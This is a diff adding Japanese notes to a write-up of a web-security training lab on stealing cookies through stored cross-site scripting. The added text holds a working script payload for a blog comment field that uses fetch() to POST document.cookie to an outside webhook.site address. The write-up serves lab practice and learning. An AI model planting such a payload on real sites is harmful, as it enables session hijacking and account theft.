@@ -24,3 +24,17 @@ POST /post/comment HTTP/1.1 Host: vulnerable-website.com Content-Length: 100 pos
 ## Lab: Exploiting cross-site scripting to steal cookies
 
 [link](https://portswigger.net/web-security/cross-site-scripting/exploiting/lab-stealing-cookies)
+
+ブログのコメント欄にstored XSSを仕込んで、クッキーを盗み取る。
+クッキーの送信先は[webhook.site](https://webhook.site/#!/59985c26-45d9-45f1-8e0b-8cfc378b69ba)を指定すると良さそうだ。
+
+```text
+<script>
+fetch('https://webhook.site/59985c26-45d9-45f1-8e0b-8cfc378b69ba', {
+method: 'POST',
+mode: 'no-cors',
+body:document.cookie
+});
+</script>
+```
+
